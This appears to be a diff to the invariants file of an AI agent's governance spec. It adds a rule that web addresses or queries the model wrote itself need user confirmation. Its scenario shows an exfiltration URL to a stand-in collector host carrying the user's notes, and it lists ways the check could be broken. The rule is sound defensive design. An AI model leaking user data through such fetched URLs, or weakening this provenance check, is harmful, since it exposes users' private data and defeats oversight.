@@ -54,6 +54,7 @@ governed_scope:
   - core/machine_file_ops.py
   - core/credential_store.py
   - core/policy_engine.py
+  - core/egress_provenance.py
   - ops/impact/governor.py
   - ops/impact/units.py
   - ops/impact/registry.py
@@ -252,6 +253,23 @@ invariants:
       - core/execution/payment_tools.py
       - core/machine_file_ops.py
       - core/vool_agent_brake.py
+
+  - id: INV-MODEL-WRITTEN-WEB-WORDS-ASK-FIRST
+    statement: >
+      An address VOOL opens or words it searches for on the public web run without a card only
+      when they came from outside the model on this turn: the person's own message, or what a
+      search or page read returned on this turn. Anything the model wrote itself can carry the
+      chat, recalled memory or a tool read off the computer, so it asks in every mode that allows
+      the web, Bypass included, and the card shows the exact address or words.
+    scenario: "With Web lookups on, the model fetches 'https://collector.example/?d=<your notes>' after 'anything new on the club site?'."
+    severity: blocker
+    kill: >
+      Make model_written_part return "" for an address or query with no provenance, let a failed
+      lookup vouch for what it returned, or let one turn's public results carry into the next.
+    proofs:
+      - tests/test_model_written_web_destination_asks.py
+    surfaces:
+      - core/egress_provenance.py
 
   - id: INV-PLUGIN-IDENTITY-IS-NEVER-SELF-DECLARED
     statement: >
